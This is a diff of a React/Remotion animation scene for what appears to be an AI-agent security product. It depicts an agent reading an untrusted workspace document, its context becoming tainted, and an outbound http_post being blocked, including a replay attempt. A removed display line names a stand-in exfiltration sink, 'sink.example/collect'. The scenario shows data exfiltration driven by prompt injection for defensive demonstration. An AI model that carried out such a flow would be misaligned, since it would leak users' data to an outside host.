+														{isTainted ? "IRREVERSIBLE" : "CLEAN"}
 													</span>
 												</div>
 											</div>
 
-											{/* Beat 3: Outbound Sink Interception + DENY (-32003) Card */}
+											{/* Beat 3: Outbound Sink Deflection + DENY (-32003) */}
 											<div
 												style={{
 													flex: 1,
 													display: "flex",
 													flexDirection: "column",
 													justifyContent: "center",
-													gap: 12,
-													marginTop: 12,
-													marginBottom: 12,
+													marginTop: 10,
+													marginBottom: 10,
 												}}
 											>
 												{!isDenied ? (
 													<div
 														style={{
 															padding: "18px 20px",
-															borderRadius: 14,
+															borderRadius: 12,
 															backgroundColor: COLORS.surfaceElevated,
-															border: `1px solid ${isTainted ? `${COLORS.tainted}66` : COLORS.border}`,
+															borderLeft: `4px solid ${isTainted ? COLORS.tainted : COLORS.accent}`,
 															fontFamily: FONTS.mono,
 															fontSize: 18,
 															color: COLORS.textMuted,
@@ -1043,47 +992,24 @@ export const Scene04SplitAttack: React.FC = () => {
 																? "01 // read_workspace_doc -> UNTRUSTED PAYLOAD"
 																: "00 // 127.0.0.1 PROXY READY"}
 														</div>
-														<div
-															style={{
-																opacity:
-																	frame >= sinkHitFrame ? sinkHitOpacity : 0.85,
-															}}
-														>
+														<div>
 															{frame >= sinkHitFrame
-																? "02 // Outbound http_post hitting sink policy gate..."
+																? "02 // Outbound http_post hitting sink digest gate..."
 																: isTainted
-																	? "Lattice escalated permanently to TAINTED_EXTERNAL."
+																	? "Monotonic context escalated permanently."
 																	: "Awaiting paired synthetic fixture execution..."}
 														</div>
-														{isTainted ? (
-															<div
-																style={{
-																	marginTop: 8,
-																	paddingTop: 8,
-																	borderTop: `1px solid ${COLORS.border}`,
-																	color: COLORS.text,
-																	opacity: taintSealLineOpacity,
-																	display: "flex",
-																	justifyContent: "space-between",
-																}}
-															>
-																<span>POLICY: NO_DOWNGRADE_ON_TURN</span>
-																<span style={{ color: COLORS.tainted }}>
-																	LOCKED
-																</span>
-															</div>
-														) : null}
 													</div>
 												) : (
 													<div
 														style={{
 															opacity: denyOpacity,
 															transform: `scale(${denyScale.toFixed(4)})`,
-															padding: "18px 20px",
-															borderRadius: 16,
+															padding: "16px 20px",
+															borderRadius: 14,
 															backgroundColor: `${COLORS.deny}18`,
 															border: `1.5px solid ${COLORS.deny}`,
-															boxShadow: `0 0 32px -12px ${COLORS.denyGlow}`,
+															boxShadow: `0 0 28px -12px ${COLORS.denyGlow}`,
 															display: "flex",
 															flexDirection: "column",
 															gap: 10,
@@ -1103,10 +1029,7 @@ export const Scene04SplitAttack: React.FC = () => {
 																	gap: 10,
 																}}
 															>
-																<AegisIcons.XCircle
-																	size={24}
-																	color={COLORS.deny}
-																/>
+																<AegisMark size={26} color={COLORS.deny} />
 																<span
 																	style={{
 																		fontFamily: FONTS.display,
@@ -1121,7 +1044,7 @@ export const Scene04SplitAttack: React.FC = () => {
 															<span
 																style={{
 																	fontFamily: FONTS.mono,
-																	fontSize: 17,
+																	fontSize: 16,
 																	color: COLORS.clean,
 																	fontWeight: 700,
 																}}
@@ -1132,12 +1055,10 @@ export const Scene04SplitAttack: React.FC = () => {
 
 														<div
 															style={{
-																padding: "12px 14px",
-																borderRadius: 10,
-																backgroundColor: COLORS.ground,
-																border: `1px solid ${COLORS.border}`,
+																paddingTop: 10,
+																borderTop: `1px solid ${COLORS.border}`,
 																fontFamily: FONTS.mono,
-																fontSize: 18,
+																fontSize: 17,
 																lineHeight: 1.45,
 																color: COLORS.text,
 															}}
@@ -1151,16 +1072,12 @@ export const Scene04SplitAttack: React.FC = () => {
 																	sha256:7c9e4b1a...
 																</span>
 															</div>
-															<div style={{ color: COLORS.textMuted }}>
-																sink: https://sink.example/collect ·
-																BOUND_TO_DIGEST
-															</div>
 															<div
 																style={{
 																	marginTop: 8,
 																	height: 4,
 																	borderRadius: 999,
-																	backgroundColor: COLORS.surface,
+																	backgroundColor: COLORS.ground,
 																	overflow: "hidden",
 																}}
 															>
@@ -1183,7 +1100,7 @@ export const Scene04SplitAttack: React.FC = () => {
 													height: 146,
 													display: "flex",
 													flexDirection: "column",
-													justifyContent: "flex-end",
+													justifyContent: "center",
 													gap: 10,
 													position: "relative",
 												}}
@@ -1233,7 +1150,7 @@ export const Scene04SplitAttack: React.FC = () => {
 																	alignItems: "center",
 																	gap: 12,
 																	fontFamily: FONTS.mono,
-																	fontSize: 20,
+																	fontSize: 19,
 																	fontWeight: 700,
 																	color: COLORS.text,
 																}}
@@ -1245,46 +1162,13 @@ export const Scene04SplitAttack: React.FC = () => {
 																<span>[ Approve 1-Shot Nonce ]</span>
 															</div>
 														</div>
-
-														<div
-															style={{
-																width: "76%",
-																display: "flex",
-																alignItems: "center",
-																gap: 10,
-																fontFamily: FONTS.mono,
-																fontSize: 15,
-																color: COLORS.textMuted,
-															}}
-														>
-															<span>QUEUE</span>
-															<div
-																style={{
-																	flex: 1,
-																	height: 4,
-																	borderRadius: 999,
-																	backgroundColor: COLORS.ground,
-																	overflow: "hidden",
-																}}
-															>
-																<div
-																	style={{
-																		width: `${queueReadySweep.toFixed(1)}%`,
-																		height: "100%",
-																		backgroundColor: COLORS.accent,
-																	}}
-																/>
-															</div>
-															<span>READY</span>
-														</div>
 													</div>
 												) : (
 													<>
-														{/* 1-SHOT NONCE CONSUMED (ALLOW x1) */}
 														<div
 															style={{
 																opacity: nonceAllowOpacity,
-																transform: `translateY(${interpolate(nonceAllowSpring, [0, 1], [16, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
+																transform: `translateY(${interpolate(nonceAllowSpring, [0, 1], [14, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
 																padding: "11px 16px",
 																borderRadius: 12,
 																backgroundColor: `${COLORS.clean}1F`,
@@ -1293,7 +1177,7 @@ export const Scene04SplitAttack: React.FC = () => {
 																alignItems: "center",
 																justifyContent: "space-between",
 																fontFamily: FONTS.mono,
-																fontSize: 18,
+																fontSize: 17,
 															}}
 														>
 															<div
@@ -1317,16 +1201,17 @@ export const Scene04SplitAttack: React.FC = () => {
 																</span>
 															</div>
 															<span style={{ color: COLORS.textMuted }}>
-																nonce:0x9f2a41c
+																0x9f2a41c
 															</span>
 														</div>
 
-														{/* 2nd REPLAY request bounces off crimson shield */}
+														{/* Padded container ensures REPLAY REJECTED never clips left border! */}
 														<div
 															style={{
 																display: "flex",
 																alignItems: "center",
-																gap: 12,
+																gap: 14,
+																paddingLeft: 26,
 																opacity: replayOpacity,
 															}}
 														>
@@ -1340,36 +1225,27 @@ export const Scene04SplitAttack: React.FC = () => {
 																	border: `1.5px solid ${COLORS.deny}`,
 																	display: "flex",
 																	alignItems: "center",
-																	justifyContent: "space-between",
+																	gap: 10,
 																	fontFamily: FONTS.mono,
-																	fontSize: 18,
+																	fontSize: 17,
 																}}
 															>
-																<div
+																<AegisIcons.XCircle
+																	size={20}
+																	color={COLORS.deny}
+																/>
+																<span
 																	style={{
-																		display: "flex",
-																		alignItems: "center",
-																		gap: 10,
+																		color: COLORS.deny,
+																		fontWeight: 700,
 																	}}
 																>
-																	<AegisIcons.XCircle
-																		size={20}
-																		color={COLORS.deny}
-																	/>
-																	<span
-																		style={{
-																			color: COLORS.deny,
-																			fontWeight: 700,
-																		}}
-																	>
-																		{isReplayRejected
-																			? "REPLAY REJECTED · NONCE_CONSUMED"
-																			: "REPLAY: http_post { 0x9f2a41c }"}
-																	</span>
-																</div>
+																	{isReplayRejected
+																		? "REPLAY REJECTED · NONCE_CONSUMED"
+																		: "REPLAY: http_post { 0x9f2a41c }"}
+																</span>
 															</div>
 
-															{/* Crimson Impact Shield */}
 															<div
 																style={{
 																	width: 50,
@@ -1384,27 +1260,11 @@ export const Scene04SplitAttack: React.FC = () => {
 																	opacity: isReplayRejected ? 1 : 0.45,
 																}}
 															>
-																<AegisIcons.Shield
-																	size={25}
+																<AegisMark
+																	size={28}
 																	color={COLORS.deny}
 																/>
 															</div>
-														</div>
-
-														<div
-															style={{
-																opacity: replayLedgerOpacity,
-																display: "flex",
-																justifyContent: "space-between",
-																fontFamily: FONTS.mono,
-																fontSize: 15,
-																color: COLORS.textMuted,
-															}}
-														>
-															<span>LEDGER: REPLAY_BLOCKED_SEALED</span>
-															<span style={{ color: COLORS.clean }}>
-																EXFILTRATION: 0 BYTES
-															</span>
 														</div>
 													</>
 												)}
@@ -1414,11 +1274,11 @@ export const Scene04SplitAttack: React.FC = () => {
 								</div>
 							</MotionBlurGroup>
 
-							{/* Interactive Cursor clicking [ Approve 1-Shot Nonce ] inside CameraRig coordinates */}
+							{/* Interactive Cursor visible clicking [ Approve 1-Shot Nonce ] */}
 							<AnimatedCursor
 								waypoints={cursorWaypoints}
 								enterFrame={cursorEnterFrame}
-								exitFrame={cursorClickFrame + 56}
+								exitFrame={cursorClickFrame + 38}
 								accentColor={COLORS.accent}
 							/>
 						</CameraRig>
@@ -1426,12 +1286,11 @@ export const Scene04SplitAttack: React.FC = () => {
 				</AbsoluteFill>
 			</CutTheCurve>
 
-			<HudOverlay
+			<ChapterChrome
 				sceneIndex={SCENES.splitAttack.index}
 				sceneTitle={SCENES.splitAttack.title}
 				globalStartFrame={SCENES.splitAttack.start}
 				accentColor={rightAccent}
-				statusTag={hudStatus}
 			/>
 		</StageFrame>
 	);
